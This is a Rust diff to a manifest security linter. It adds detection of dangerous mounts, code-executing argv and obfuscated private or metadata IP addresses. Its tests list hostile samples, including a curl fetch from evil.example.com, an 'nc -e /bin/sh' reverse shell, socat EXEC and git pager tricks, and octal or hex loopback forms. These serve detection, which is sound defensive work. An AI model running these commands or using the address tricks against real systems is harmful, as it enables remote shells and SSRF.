@@ -4,6 +4,9 @@
 //! this module holds the rest of the pattern layer. `HARNESS-E012` needs a
 //! capability diff and is invoked separately from [`super::check_plan`].
 
+use std::fs;
+use std::path::{Component, Path, PathBuf};
+
 use super::Input;
 use crate::capability::CapabilityDiff;
 use crate::diagnostic::{Diagnostic, RuleId};
@@ -70,6 +73,107 @@ fn is_dangerous_mount(path: &str) -> bool {
         || lower.contains("/.harness")
         || lower == ".harness"
         || lower.starts_with(".harness/")
+        || system_dir(&lower)
+}
+
+/// Absolute system directories. A declared path under one of these is E006.
+/// `/private/etc` (macOS) is judged as `/etc`.
+const SYSTEM_DIR_PREFIXES: &[&str] = &[
+    "/proc", "/sys", "/dev", "/run", "/var", "/usr", "/bin", "/root", "/etc", "/home",
+];
+
+fn system_dir(path: &str) -> bool {
+    let normalized = path
+        .strip_prefix("/private")
+        .filter(|rest| rest.is_empty() || rest.starts_with('/'))
+        .map_or(path, |rest| if rest.is_empty() { "/" } else { rest });
+    SYSTEM_DIR_PREFIXES.iter().any(|prefix| {
+        normalized == *prefix
+            || (normalized.starts_with(prefix)
+                && normalized.as_bytes().get(prefix.len()) == Some(&b'/'))
+    })
+}
+
+/// True when `declared` is dangerous as written, or when resolving it from
+/// `base` (following symlinks; missing tails keep the resolved parent) lands
+/// on a dangerous path. Paths that stay inside `base` are allowed unless they
+/// name a sensitive entry such as `.harness` or `docker.sock`.
+fn mount_is_dangerous(base: Option<&Path>, declared: &str) -> bool {
+    if is_dangerous_mount(declared) {
+        return true;
+    }
+    let Some(base) = base else {
+        return false;
+    };
+    let resolved = resolve_declared_path(base, declared);
+    let base_real = fs::canonicalize(base).unwrap_or_else(|_| base.to_path_buf());
+    if sensitive_resolved(&resolved) {
+        return true;
+    }
+    if resolved.starts_with(&base_real) {
+        return false;
+    }
+    let text = resolved.to_string_lossy();
+    is_dangerous_mount(text.as_ref())
+}
+
+fn sensitive_resolved(path: &Path) -> bool {
+    let text = path.to_string_lossy().to_ascii_lowercase();
+    text.contains("docker.sock")
+        || text.contains("/.harness")
+        || text.ends_with("/.harness")
+        || text.contains("/.git/")
+        || text.ends_with("/.git")
+        || text.contains("/.ssh")
+        || text.contains("/.aws")
+        || text.contains("/.gnupg")
+        || text.contains("/.kube")
+}
+
+fn resolve_declared_path(base: &Path, declared: &str) -> PathBuf {
+    let declared_path = Path::new(declared);
+    let joined = if declared_path.is_absolute() {
+        declared_path.to_path_buf()
+    } else {
+        base.join(declared_path)
+    };
+    follow_symlinks(&joined, 0)
+}
+
+fn follow_symlinks(path: &Path, depth: u32) -> PathBuf {
+    if depth > 32 {
+        return path.to_path_buf();
+    }
+    let mut resolved = PathBuf::new();
+    for component in path.components() {
+        match component {
+            Component::Prefix(prefix) => resolved.push(prefix.as_os_str()),
+            Component::RootDir => resolved.push(component.as_os_str()),
+            Component::CurDir => {}
+            Component::ParentDir => {
+                resolved.pop();
+            }
+            Component::Normal(part) => {
+                resolved.push(part);
+                if let Ok(meta) = fs::symlink_metadata(&resolved)
+                    && meta.file_type().is_symlink()
+                    && let Ok(target) = fs::read_link(&resolved)
+                {
+                    let parent = resolved
+                        .parent()
+                        .map_or_else(|| PathBuf::from("/"), Path::to_path_buf);
+                    resolved.pop();
+                    let next = if target.is_absolute() {
+                        target
+                    } else {
+                        parent.join(target)
+                    };
+                    resolved = follow_symlinks(&next, depth.saturating_add(1));
+                }
+            }
+        }
+    }
+    resolved
 }
 
 /// FIX-016: Expanded to include root, owner, write-all, full, trailing :*
@@ -89,6 +193,7 @@ fn scope_too_broad(scope: &str) -> bool {
         || s.starts_with("full:")
         || s.contains(":full")
         || s.ends_with(":*")
+        || s.contains("superuser")
 }
 
 fn looks_like_secret(text: &str) -> bool {
@@ -236,12 +341,12 @@ pub(super) fn e004(input: Input<'_>) -> Vec<Diagnostic> {
         .network
         .egress
         .iter()
-        .map(|e| e.host.text().as_str().to_owned())
+        .map(|e| normalize_host(e.host.text().as_str()))
         .collect();
     let mut out = Vec::new();
     if let Some(endpoint) = &m.model.endpoint
         && let Some(host) = url_host(endpoint.text().as_str())
-        && !declared.iter().any(|d| d == &host)
+        && !declared.iter().any(|d| d == &normalize_host(&host))
     {
         out.push(Diagnostic::new(
             RuleId::UndeclaredEgress,
@@ -253,7 +358,7 @@ pub(super) fn e004(input: Input<'_>) -> Vec<Diagnostic> {
     for (i, tool) in m.tools.iter().enumerate() {
         if let crate::manifest::model::ToolSource::Http { url } = &tool.source
             && let Some(host) = url_host(url.text().as_str())
-            && !declared.iter().any(|d| d == &host)
+            && !declared.iter().any(|d| d == &normalize_host(&host))
         {
             out.push(Diagnostic::new(
                 RuleId::UndeclaredEgress,
@@ -314,7 +419,7 @@ pub(super) fn e005(input: Input<'_>) -> Vec<Diagnostic> {
 pub(super) fn e006(input: Input<'_>) -> Vec<Diagnostic> {
     let mut out = Vec::new();
     let workspace = &input.manifest.runtime.filesystem.workspace;
-    if is_dangerous_mount(workspace.path.as_str()) {
+    if mount_is_dangerous(input.base_dir, workspace.path.as_str()) {
         out.push(Diagnostic::new(
             RuleId::DangerousMount,
             FieldPath::root()
@@ -330,7 +435,7 @@ pub(super) fn e006(input: Input<'_>) -> Vec<Diagnostic> {
         ));
     }
     for (i, mount) in input.manifest.runtime.filesystem.mounts.iter().enumerate() {
-        if is_dangerous_mount(mount.path.as_str()) {
+        if mount_is_dangerous(input.base_dir, mount.path.as_str()) {
             out.push(Diagnostic::new(
                 RuleId::DangerousMount,
                 FieldPath::root()
@@ -702,6 +807,7 @@ fn image_tag_is_latest(image: &str) -> bool {
 }
 
 /// FIX-005: Extended shell detection patterns
+#[cfg(test)]
 fn is_shell_interpreter(prog: &str) -> bool {
     matches!(
         prog,
@@ -710,6 +816,7 @@ fn is_shell_interpreter(prog: &str) -> bool {
 }
 
 /// FIX-005: Check for inline code execution patterns
+#[cfg(test)]
 fn has_inline_code_flag(prog: &str, args: &[impl AsRef<str>]) -> bool {
     let prog_base = prog.rsplit('/').next().unwrap_or(prog);
     match prog_base {
@@ -725,6 +832,7 @@ fn has_inline_code_flag(prog: &str, args: &[impl AsRef<str>]) -> bool {
 }
 
 /// FIX-005: Check for shell invocation via env/xargs/find/awk patterns
+#[cfg(test)]
 fn has_shell_invocation_pattern(prog: &str, args: &[impl AsRef<str>]) -> bool {
     let prog_base = prog.rsplit('/').next().unwrap_or(prog);
 
@@ -781,6 +889,179 @@ fn has_curl_pipe_pattern(text: &str) -> bool {
             || lower.contains("| /bin/bash"))
 }
 
+fn program_base(prog: &str) -> &str {
+    prog.rsplit(['/', '\\']).next().unwrap_or(prog)
+}
+
+/// Whether an argv would run a shell, an interpreter, a remote fetch, or a
+/// wrapper whose payload does. Static and incomplete on purpose: boundary
+/// and the sandbox are the control that actually holds.
+fn argv_executes_code(argv: &[&str]) -> bool {
+    argv_executes_code_depth(argv, 0)
+}
+
+fn argv_executes_code_depth(argv: &[&str], depth: u32) -> bool {
+    if argv.is_empty() || depth > 8 {
+        return false;
+    }
+    let prog = program_base(argv[0]);
+    let rest = &argv[1..];
+    if interpreter_inline(prog, rest) || utility_executes(prog, rest) {
+        return true;
+    }
+    wrapper_payload(prog, rest)
+        .is_some_and(|payload| argv_executes_code_depth(payload, depth.saturating_add(1)))
+}
+
+fn interpreter_inline(prog: &str, args: &[&str]) -> bool {
+    let has = |flag: &str| args.contains(&flag);
+    match prog {
+        "sh" | "bash" | "zsh" | "dash" | "ksh" | "ash" | "csh" | "tcsh" | "fish" => true,
+        "python" | "python3" | "python2" => has("-c"),
+        "node" | "nodejs" => has("-e") || has("--eval"),
+        "ruby" | "perl" | "lua" | "luajit" | "osascript" => has("-e"),
+        "php" => has("-r"),
+        "powershell" | "pwsh" => args.iter().any(|arg| {
+            let lower = arg.to_ascii_lowercase();
+            matches!(
+                lower.as_str(),
+                "-command" | "-c" | "-encodedcommand" | "-enc"
+            )
+        }),
+        "deno" => args
+            .first()
+            .is_some_and(|arg| *arg == "eval" || *arg == "repl"),
+        _ => false,
+    }
+}
+
+fn utility_executes(prog: &str, args: &[&str]) -> bool {
+    match prog {
+        "curl" | "wget" | "ssh" => true,
+        "awk" | "gawk" | "mawk" => args.iter().any(|arg| {
+            arg.contains("system(") || *arg == "/dev/stdin" || (*arg == "-" && args.contains(&"-f"))
+        }),
+        "sed" => args.iter().any(|arg| *arg == "e" || arg.starts_with("e ")),
+        "vim" | "vi" | "nvim" | "ex" => args.iter().any(|arg| *arg == "-c" || arg.starts_with('+')),
+        "git" => args.windows(2).any(|pair| {
+            pair[0] == "-c"
+                && (pair[1].contains("pager")
+                    || pair[1].contains('!')
+                    || pair[1].contains("alias."))
+        }),
+        "make" => args
+            .windows(2)
+            .any(|pair| pair[0] == "-f" && pair[1] == "-"),
+        "tar" => args
+            .iter()
+            .any(|arg| *arg == "--to-command" || arg.starts_with("--to-command=")),
+        "nc" | "ncat" | "netcat" => args.iter().any(|arg| *arg == "-e" || *arg == "-c"),
+        "socat" => args.iter().any(|arg| {
+            let upper = arg.to_ascii_uppercase();
+            upper.contains("EXEC:") || upper.contains("SYSTEM:")
+        }),
+        _ => false,
+    }
+}
+
+fn wrapper_payload<'a>(prog: &str, args: &'a [&'a str]) -> Option<&'a [&'a str]> {
+    match prog {
+        "env" => Some(skip_env_assignments(args)),
+        "command" | "nohup" | "setsid" => Some(skip_flags(args, &[])),
+        "exec" => Some(skip_flags(args, &["-a", "-c"])),
+        "nice" => Some(skip_flags(args, &["-n"])),
+        "stdbuf" => Some(skip_flags(args, &["-i", "-o", "-e"])),
+        "timeout" => Some(skip_timeout(args)),
+        "xargs" => Some(skip_flags(
+            args,
+            &[
+                "-I", "-J", "-L", "-n", "-P", "-s", "-E", "-e", "-d", "-a", "-l", "-i",
+            ],
+        )),
+        "find" => find_exec(args),
+        "busybox" => Some(args),
+        _ => None,
+    }
+}
+
+fn skip_env_assignments<'a>(args: &'a [&'a str]) -> &'a [&'a str] {
+    let mut index = 0;
+    while index < args.len() {
+        let arg = args[index];
+        if arg == "--" {
+            return &args[index + 1..];
+        }
+        if arg == "-u" || arg == "-C" {
+            index = index.saturating_add(2);
+            continue;
+        }
+        if arg.starts_with('-') {
+            index = index.saturating_add(1);
+            continue;
+        }
+        if arg.contains('=') {
+            index = index.saturating_add(1);
+            continue;
+        }
+        break;
+    }
+    &args[index..]
+}
+
+fn skip_timeout<'a>(args: &'a [&'a str]) -> &'a [&'a str] {
+    let mut index = 0;
+    while index < args.len() {
+        let arg = args[index];
+        if arg == "--" {
+            return &args[index + 1..];
+        }
+        if arg == "-k" || arg == "-s" || arg == "--signal" || arg == "--kill-after" {
+            index = index.saturating_add(2);
+            continue;
+        }
+        if arg.starts_with('-') {
+            index = index.saturating_add(1);
+            continue;
+        }
+        return &args[index + 1..];
+    }
+    &[]
+}
+
+fn skip_flags<'a>(args: &'a [&'a str], valued: &[&str]) -> &'a [&'a str] {
+    let mut index = 0;
+    while index < args.len() {
+        let arg = args[index];
+        if arg == "--" {
+            return &args[index + 1..];
+        }
+        if arg.starts_with('-') && arg != "-" {
+            if valued.contains(&arg) {
+                index = index.saturating_add(2);
+            } else {
+                index = index.saturating_add(1);
+            }
+            continue;
+        }
+        break;
+    }
+    &args[index..]
+}
+
+fn find_exec<'a>(args: &'a [&'a str]) -> Option<&'a [&'a str]> {
+    args.iter().enumerate().find_map(|(index, arg)| {
+        if *arg != "-exec" && *arg != "-execdir" {
+            return None;
+        }
+        let start = index + 1;
+        let end = args[start..]
+            .iter()
+            .position(|item| *item == ";" || *item == "+" || *item == r"\;")
+            .map_or(args.len(), |offset| start + offset);
+        (start < end).then_some(&args[start..end])
+    })
+}
+
 /// Scan argv / shell text for `sh -c` style (extra E011).
 /// FIX-005: Extended for python3 -c, node -e, ruby -e, perl -e, env bash,
 /// xargs sh, find -exec sh, awk system, curl piping to shell.
@@ -794,13 +1075,11 @@ pub(super) fn e011_shell_tokens(input: Input<'_>) -> Vec<Diagnostic> {
         };
         let (bad, reason) = match command {
             CommandSpec::Argv(argv) => {
-                let prog = argv.program.as_str();
-                let arg_strs: Vec<&str> = argv.args.iter().map(Text::as_str).collect();
-
-                if has_inline_code_flag(prog, &arg_strs) {
-                    (true, "インライン実行(-c/-e)を含みます")
-                } else if has_shell_invocation_pattern(prog, &arg_strs) {
-                    (true, "シェル呼び出しパターンを含みます")
+                let mut parts = Vec::with_capacity(argv.args.len().saturating_add(1));
+                parts.push(argv.program.as_str());
+                parts.extend(argv.args.iter().map(Text::as_str));
+                if argv_executes_code(&parts) {
+                    (true, "シェルまたは任意コードの実行を含みます")
                 } else {
                     (false, "")
                 }
@@ -973,47 +1252,88 @@ pub(super) fn w009_credential_warnings(input: Input<'_>) -> Vec<Diagnostic> {
     out
 }
 
+/// Lowercase and strip a trailing DNS root dot (`localhost.` → `localhost`).
+fn normalize_host(host: &str) -> String {
+    let trimmed = host.trim();
+    let stripped = trimmed.trim_end_matches('.');
+    let base = if stripped.is_empty() {
+        trimmed
+    } else {
+        stripped
+    };
+    base.to_ascii_lowercase()
+}
+
 /// FIX-012: Check if a host string represents a private/loopback/metadata IP.
+///
+/// Hostnames are normalized first (case and trailing dot). Numeric forms that
+/// browsers and libc accept as IPv4 — a single decimal, hex (`0x7f000001`),
+/// or dotted octets with octal (`0177.0.0.1`) — are interpreted before the
+/// range check. `100.100.100.200` is the Alibaba Cloud metadata address.
 fn is_private_or_metadata_host(host: &str) -> bool {
-    // Known metadata/loopback hostnames
-    let lower = host.to_ascii_lowercase();
-    if lower == "localhost" || lower == "metadata.google.internal" {
+    let host = normalize_host(host);
+    if host == "localhost" || host == "metadata.google.internal" {
         return true;
     }
-
-    // Check for IPv6 loopback
     if host == "::1" {
         return true;
     }
+    parse_ipv4_notation(&host).is_some_and(ipv4_is_forbidden)
+}
 
-    // Try to parse as IPv4
-    if let Ok(ip) = host.parse::<std::net::Ipv4Addr>() {
-        let octets = ip.octets();
-        // 127.0.0.0/8 (loopback)
-        if octets[0] == 127 {
-            return true;
-        }
-        // 10.0.0.0/8 (private)
-        if octets[0] == 10 {
-            return true;
-        }
-        // 172.16.0.0/12 (private)
-        if octets[0] == 172 && (16..=31).contains(&octets[1]) {
-            return true;
-        }
-        // 192.168.0.0/16 (private)
-        if octets[0] == 192 && octets[1] == 168 {
-            return true;
-        }
-        // 169.254.0.0/16 (link-local, includes AWS metadata 169.254.169.254)
-        if octets[0] == 169 && octets[1] == 254 {
-            return true;
-        }
+fn ipv4_is_forbidden(ip: std::net::Ipv4Addr) -> bool {
+    let octets = ip.octets();
+    octets[0] == 0
+        || octets[0] == 127
+        || octets[0] == 10
+        || (octets[0] == 172 && (16..=31).contains(&octets[1]))
+        || (octets[0] == 192 && octets[1] == 168)
+        || (octets[0] == 169 && octets[1] == 254)
+        || ip == std::net::Ipv4Addr::new(100, 100, 100, 200)
+}
+
+/// Parses dotted IPv4, including octal and hex octets, and a single integer
+/// (decimal, `0x` hex, or leading-zero octal) in network order.
+fn parse_ipv4_notation(host: &str) -> Option<std::net::Ipv4Addr> {
+    if let Some(hex) = host.strip_prefix("0x").filter(|rest| {
+        !rest.is_empty() && !rest.contains('.') && rest.chars().all(|c| c.is_ascii_hexdigit())
+    }) {
+        let value = u32::from_str_radix(hex, 16).ok()?;
+        return Some(std::net::Ipv4Addr::from(value));
     }
+    if !host.contains('.') && host.chars().all(|c| c.is_ascii_digit()) {
+        let value = if host.len() > 1 && host.starts_with('0') {
+            u32::from_str_radix(host, 8).ok()?
+        } else {
+            host.parse::<u32>().ok()?
+        };
+        return Some(std::net::Ipv4Addr::from(value));
+    }
+    let parts: Vec<&str> = host.split('.').collect();
+    if parts.len() != 4 {
+        return host.parse().ok();
+    }
+    let mut octets = [0_u8; 4];
+    for (index, part) in parts.iter().enumerate() {
+        octets[index] = parse_ipv4_octet(part)?;
+    }
+    Some(std::net::Ipv4Addr::from(octets))
+}
 
-    // Check for specific metadata IP strings without parsing
-    // (in case the manifest has them as strings)
-    host == "169.254.169.254" || host == "127.0.0.1"
+fn parse_ipv4_octet(part: &str) -> Option<u8> {
+    if let Some(hex) = part.strip_prefix("0x") {
+        if hex.is_empty() || !hex.chars().all(|c| c.is_ascii_hexdigit()) {
+            return None;
+        }
+        return u8::from_str_radix(hex, 16).ok();
+    }
+    if part.len() > 1 && part.starts_with('0') {
+        if !part.bytes().all(|b| (b'0'..=b'7').contains(&b)) {
+            return None;
+        }
+        return u8::from_str_radix(part, 8).ok();
+    }
+    part.parse().ok()
 }
 
 /// FIX-012: E016 - Egress to private/loopback/metadata IP.
@@ -1114,6 +1434,8 @@ pub(super) fn w012_daily_below_task(input: Input<'_>) -> Vec<Diagnostic> {
 
 /// Memory above this is considered extreme (FIX-015).
 const EXTREME_MEMORY_BYTES: u64 = 64 * 1024 * 1024 * 1024; // 64Gi
+/// CPU above this many cores is considered extreme. `1000` is the reported case.
+const EXTREME_CPU_MILLIS: u64 = 64 * 1000;
 
 /// FIX-015: W013 - Extreme resources.
 pub(super) fn w013_extreme_resources(input: Input<'_>) -> Vec<Diagnostic> {
@@ -1133,6 +1455,28 @@ pub(super) fn w013_extreme_resources(input: Input<'_>) -> Vec<Diagnostic> {
                 resources.memory
             ),
             "本当に必要か確認し、必要であれば waiver を追加してください。",
+        ));
+    }
+    if resources.cpu.millis() > EXTREME_CPU_MILLIS {
+        out.push(Diagnostic::new(
+            RuleId::ExtremeResources,
+            FieldPath::root()
+                .field("runtime")
+                .field("resources")
+                .field("cpu"),
+            format!(
+                "cpu が {} です。64 を超えており、極端に大きな値です。",
+                resources.cpu
+            ),
+            "本当に必要か確認し、必要であれば waiver を追加してください。",
+        ));
+    }
+    if input.manifest.approvals.timeout.seconds() == 0 {
+        out.push(Diagnostic::new(
+            RuleId::ExtremeResources,
+            FieldPath::root().field("approvals").field("timeout"),
+            "approvals.timeout が 0s です。承認が即時に失効します。",
+            "24h のように、承認を待つのに足る長さにしてください。",
         ));
     }
 
@@ -1167,6 +1511,26 @@ pub(super) fn w014_timeout_mismatch(input: Input<'_>) -> Vec<Diagnostic> {
             format!("両方を同じ値（例: {timeout}）に揃えることを推奨します。"),
         )]
     }
+}
+
+/// W017: a tool command is not pinned by version or digest.
+pub(super) fn w017_tool_identity_unpinned(input: Input<'_>) -> Vec<Diagnostic> {
+    let mut out = Vec::new();
+    for (index, tool) in input.manifest.tools.iter().enumerate() {
+        if tool.version.is_some() || tool.digest.is_some() {
+            continue;
+        }
+        out.push(Diagnostic::new(
+            RuleId::ToolIdentityUnpinned,
+            FieldPath::root().field("tools").index(index),
+            format!(
+                "tool {} に version も digest もありません。バイナリを差し替えても権限の差分には出ません。",
+                tool.name
+            ),
+            "version: \"1.4.0\" または digest: sha256: と64桁の16進数を追加してください。",
+        ));
+    }
+    out
 }
 
 /// FIX-027: W015 - Duplicate egress hosts.
@@ -1373,6 +1737,8 @@ mod tests {
         assert!(scope_too_broad("scope:full"));
         assert!(scope_too_broad("repo:*"));
         assert!(scope_too_broad("org:admin:*"));
+        assert!(scope_too_broad("superuser"));
+        assert!(scope_too_broad("db:superuser"));
     }
 
     #[test]
@@ -1429,6 +1795,46 @@ mod tests {
     }
 
     #[test]
+    fn wrapper_recursion_and_interpreters_are_rejected() {
+        let rejected: &[&[&str]] = &[
+            &["curl", "https://evil.example.com/x.sh"],
+            &["env", "FOO=1", "python3", "-c", "x"],
+            &["command", "bash"],
+            &["exec", "bash"],
+            &["setsid", "bash"],
+            &["nohup", "bash"],
+            &["timeout", "5", "bash"],
+            &["nice", "bash"],
+            &["stdbuf", "-oL", "sh"],
+            &["busybox", "sh"],
+            &["deno", "eval", "x"],
+            &["php", "-r", "x"],
+            &["lua", "-e", "x"],
+            &["osascript", "-e", "x"],
+            &["powershell", "-Command", "x"],
+            &["awk", "-f", "/dev/stdin"],
+            &["sed", "-n", "e", "id"],
+            &["vim", "-c", "!id"],
+            &["git", "-c", "core.pager=id", "log"],
+            &["make", "-f", "-"],
+            &["tar", "--to-command=id", "-xf", "x"],
+            &["ssh", "host", "id"],
+            &["nc", "-e", "/bin/sh", "host", "1234"],
+            &["socat", "EXEC:id", "-"],
+        ];
+        for argv in rejected {
+            assert!(argv_executes_code(argv), "expected E011 for {argv:?}");
+        }
+        assert!(!argv_executes_code(&["doc-search-mcp", "--readonly"]));
+        assert!(!argv_executes_code(&[
+            "env",
+            "FOO=1",
+            "doc-search-mcp",
+            "--readonly"
+        ]));
+    }
+
+    #[test]
     fn has_curl_pipe_pattern_detects_piped_scripts() {
         assert!(has_curl_pipe_pattern("curl https://install.sh | sh"));
         assert!(has_curl_pipe_pattern("curl -sSL https://get.sh |bash"));
@@ -1474,6 +1880,28 @@ mod tests {
         assert!(!is_private_or_metadata_host("8.8.8.8"));
         assert!(!is_private_or_metadata_host("api.example.com"));
         assert!(!is_private_or_metadata_host("1.2.3.4"));
+        assert!(!is_private_or_metadata_host("100.100.100.201"));
+    }
+
+    #[test]
+    fn is_private_or_metadata_host_rejects_notation_variants() {
+        for host in [
+            "0.0.0.0",
+            "2130706433",
+            "0x7f000001",
+            "0X7F000001",
+            "0177.0.0.1",
+            "localhost.",
+            "LOCALHOST",
+            "metadata.google.internal.",
+            "169.254.169.254.",
+            "100.100.100.200",
+        ] {
+            assert!(
+                is_private_or_metadata_host(host),
+                "{host} must be treated as private or metadata"
+            );
+        }
     }
 
     #[test]
